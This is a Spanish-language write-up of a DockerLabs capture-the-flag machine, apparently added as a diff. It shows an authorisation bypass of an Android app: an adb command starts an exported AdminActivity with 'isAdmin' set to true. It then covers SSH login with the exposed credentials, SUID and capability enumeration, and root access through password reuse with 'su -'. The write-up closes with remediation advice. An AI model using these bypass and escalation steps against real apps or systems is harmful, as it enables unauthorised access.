@@ -1,0 +1,453 @@
+# AdminBypassCTF — DockerLabs Write-Up
+
+## Información de la máquina
+
+| Campo                | Detalle            |
+| -------------------- | ------------------ |
+| **Laboratorio**      | AdminBypassCTF     |
+| **Plataforma**       | DockerLabs         |
+| **Tipo**             | Android / Linux    |
+| **Acceso inicial**   | Aplicación Android |
+| **Acceso remoto**    | SSH                |
+| **Usuario**          | `pingu`            |
+| **Privilegio final** | `root`             |
+
+---
+
+# 1. Introducción
+
+El objetivo del laboratorio consiste en conseguir acceso a un panel de administrador oculto dentro de una aplicación Android.
+
+La aplicación dispone de una interfaz normal de login y usuario pero no existe ningún botón visible que permita acceder al panel administrativo.
+
+La clave del laboratorio consiste en analizar la aplicación y descubrir que la Activity administrativa se encuentra exportada y que su autorización depende de un parámetro recibido mediante un `Intent`.
+
+Una vez conseguido el acceso al panel se obtienen unas credenciales SSH.
+
+Finalmente se accede al sistema Linux como `pingu` y se comprueba que la misma contraseña puede reutilizarse para obtener privilegios `root`.
+
+---
+
+# 2. Análisis de la aplicación
+
+Después de obtener el APK se realizó una revisión estática de la aplicación utilizando JADX.
+
+```bash
+jadx -d /opt/dockerlabs/adminbypass /opt/dockerlabs/AdminBypassCTF.apk
+```
+
+La decompilación permitió analizar la estructura interna de la aplicación y sus diferentes Activities.
+
+Entre los componentes encontrados se identificaron:
+
+```text
+com.ctf.adminbypass.MainActivity
+com.ctf.adminbypass.UserActivity
+com.ctf.adminbypass.AdminActivity
+```
+
+---
+
+# 3. Análisis del AndroidManifest.xml
+
+La revisión del `AndroidManifest.xml` mostró que la Activity administrativa estaba declarada de la siguiente manera:
+
+```xml
+<activity
+    android:name="com.ctf.adminbypass.AdminActivity"
+    android:exported="true"/>
+```
+
+Esto resulta importante porque `android:exported="true"` permite que el componente pueda ser iniciado desde fuera del flujo normal de la aplicación.
+
+En cambio la Activity de usuario estaba configurada como:
+
+```xml
+<activity
+    android:name="com.ctf.adminbypass.UserActivity"
+    android:exported="false"/>
+```
+
+Por lo tanto `AdminActivity` representaba una superficie de ataque interesante.
+
+---
+
+# 4. Análisis del código
+
+Se realizó una búsqueda de llamadas a `getBooleanExtra` dentro del código decompilado:
+
+```bash
+grep -Rni "getBooleanExtra" /opt/dockerlabs/adminbypass/ 2>/dev/null
+```
+
+El resultado relevante fue:
+
+```text
+com/ctf/adminbypass/AdminActivity.java
+```
+
+Dentro de esta Activity se encontró:
+
+```java
+boolean isAdmin =
+    getIntent().getBooleanExtra("isAdmin", false);
+```
+
+Esto permitió determinar que la aplicación esperaba un parámetro llamado:
+
+```text
+isAdmin
+```
+
+y que su valor por defecto era:
+
+```text
+false
+```
+
+El control administrativo dependía directamente de este valor.
+
+---
+
+# 5. Bypass del acceso administrativo
+
+Como `AdminActivity` estaba exportada y el código obtenía el estado administrativo desde un `Intent`, fue posible iniciar la Activity directamente utilizando ADB.
+
+El comando utilizado fue:
+
+```bash
+adb shell am start \
+-n com.ctf.adminbypass/com.ctf.adminbypass.AdminActivity \
+--ez isAdmin true
+```
+
+Los elementos importantes del comando son:
+
+```text
+Package:
+com.ctf.adminbypass
+
+Activity:
+AdminActivity
+
+Extra:
+isAdmin
+
+Tipo:
+boolean
+
+Valor:
+true
+```
+
+De esta manera se consiguió acceder directamente a la pantalla administrativa sin utilizar ningún botón de la interfaz normal.
+
+---
+
+# 6. Panel de administrador
+
+El acceso directo a `AdminActivity` permitió visualizar el panel administrativo.
+
+El panel contenía las credenciales necesarias para continuar con el laboratorio mediante SSH.
+
+Este punto confirma que el bypass del control de acceso de la aplicación permitía alcanzar una funcionalidad que no estaba disponible mediante la navegación normal.
+
+![Panel administrativo](3.jpg)
+
+---
+
+# 7. Acceso SSH
+
+Con las credenciales obtenidas desde el panel administrativo se realizó la conexión contra la máquina del laboratorio.
+
+```bash
+ssh pingu@IP_DEL_LABORATORIO
+```
+
+Una vez dentro se comprobó la identidad del usuario:
+
+```bash
+whoami
+```
+
+Resultado:
+
+```text
+pingu
+```
+
+También se realizó una enumeración básica del sistema.
+
+---
+
+# 8. Enumeración de privilegios
+
+Se comprobó si `sudo` estaba disponible:
+
+```bash
+sudo -l
+```
+
+El sistema respondió:
+
+```text
+-bash: sudo: command not found
+```
+
+Por lo tanto no era posible utilizar `sudo` para realizar la escalada.
+
+También se buscaron binarios SUID:
+
+```bash
+find / -perm -4000 -type f 2>/dev/null
+```
+
+Entre los resultados aparecieron varios binarios estándar:
+
+```text
+/usr/bin/umount
+/usr/bin/chsh
+/usr/bin/newgrp
+/usr/bin/chfn
+/usr/bin/passwd
+/usr/bin/gpasswd
+/usr/bin/su
+/usr/bin/mount
+```
+
+No se encontró inicialmente un binario SUID personalizado que proporcionara una escalada directa.
+
+---
+
+# 9. Enumeración de capabilities
+
+También se realizó una búsqueda de Linux capabilities:
+
+```bash
+getcap -r / 2>/dev/null
+```
+
+No se encontraron capabilities relevantes que permitieran obtener privilegios elevados.
+
+---
+
+# 10. Escalada a root
+
+El siguiente paso consistió en comprobar si las credenciales obtenidas inicialmente podían reutilizarse para la cuenta privilegiada.
+
+Se ejecutó:
+
+```bash
+su -
+```
+
+Se introdujo la misma contraseña obtenida durante el acceso inicial.
+
+Después se verificó la identidad:
+
+```bash
+whoami
+```
+
+Resultado:
+
+```text
+root
+```
+
+Esto confirmó que la contraseña de `pingu` también era válida para `root`.
+
+![Acceso root](2.png)
+
+---
+
+# 11. Cadena de ataque
+
+La cadena completa del laboratorio puede resumirse de la siguiente manera:
+
+```text
+APK
+ │
+ ▼
+Análisis con JADX
+ │
+ ▼
+AndroidManifest.xml
+ │
+ ▼
+AdminActivity exportada
+ │
+ ▼
+getBooleanExtra("isAdmin", false)
+ │
+ ▼
+Intent con isAdmin=true
+ │
+ ▼
+Panel de administrador
+ │
+ ▼
+Credenciales SSH
+ │
+ ▼
+Usuario pingu
+ │
+ ▼
+Reutilización de contraseña
+ │
+ ▼
+su -
+ │
+ ▼
+root
+```
+
+---
+
+# 12. Vulnerabilidades identificadas
+
+## 12.1 Activity administrativa exportada
+
+La Activity administrativa estaba declarada como:
+
+```xml
+android:exported="true"
+```
+
+Esto permitía iniciar el componente desde fuera de la aplicación.
+
+**Severidad:** Alta
+
+---
+
+## 12.2 Control de autorización basado en un Intent
+
+La aplicación utilizaba:
+
+```java
+getIntent().getBooleanExtra("isAdmin", false);
+```
+
+para determinar el estado administrativo.
+
+El cliente podía proporcionar el valor necesario para activar el acceso.
+
+**Severidad:** Alta
+
+---
+
+## 12.3 Exposición de credenciales
+
+El panel administrativo proporcionaba credenciales funcionales para acceder al sistema mediante SSH.
+
+**Severidad:** Crítica
+
+---
+
+## 12.4 Reutilización de credenciales
+
+La misma contraseña podía utilizarse para la cuenta normal y posteriormente para obtener acceso como `root`.
+
+**Severidad:** Crítica
+
+---
+
+# 13. Impacto
+
+Las vulnerabilidades no actuaban de forma aislada.
+
+La combinación de todos los problemas permitió construir una cadena de compromiso completa:
+
+```text
+Aplicación Android
+        ↓
+Bypass de autorización
+        ↓
+Panel administrativo
+        ↓
+Credenciales
+        ↓
+SSH
+        ↓
+pingu
+        ↓
+Reutilización de contraseña
+        ↓
+root
+```
+
+El resultado final fue la obtención de control administrativo completo sobre el sistema del laboratorio.
+
+---
+
+# 14. Recomendaciones
+
+### Activities
+
+Las Activities administrativas que no necesiten ser accesibles externamente deberían configurarse como:
+
+```xml
+android:exported="false"
+```
+
+Si una Activity necesita estar exportada, debería existir un mecanismo de autorización adecuado.
+
+### Autorización
+
+No se debería confiar en valores enviados por el cliente mediante `Intent` para determinar privilegios.
+
+La autorización debe validarse mediante mecanismos seguros y controlados por el lado confiable de la aplicación.
+
+### Credenciales
+
+Las credenciales sensibles no deberían exponerse mediante una pantalla administrativa accesible mediante un bypass.
+
+### Contraseñas
+
+Las cuentas normales y privilegiadas deberían utilizar credenciales independientes.
+
+La contraseña de un usuario estándar nunca debería reutilizarse para `root`.
+
+### Principio de mínimo privilegio
+
+El acceso administrativo debe estar limitado únicamente a las operaciones que realmente necesiten privilegios elevados.
+
+---
+
+# 15. Resumen técnico
+
+La vulnerabilidad principal se encontraba en la combinación de una Activity administrativa exportada y un mecanismo de autorización basado en un parámetro controlable mediante `Intent`.
+
+La identificación de:
+
+```java
+getIntent().getBooleanExtra("isAdmin", false);
+```
+
+permitió determinar exactamente qué parámetro debía enviarse para acceder a la funcionalidad administrativa.
+
+Posteriormente las credenciales proporcionadas por el panel permitieron establecer una sesión SSH como `pingu`.
+
+Finalmente la reutilización de la contraseña permitió ejecutar:
+
+```bash
+su -
+```
+
+y obtener una sesión con:
+
+```text
+uid=0(root)
+```
+
+La máquina quedó completamente comprometida dentro del alcance del laboratorio.
+
+---
+
+## Autor
+
+**Joaquin Schoenfeld**
+
+Security Assessment — AdminBypassCTF
+
+DockerLabs
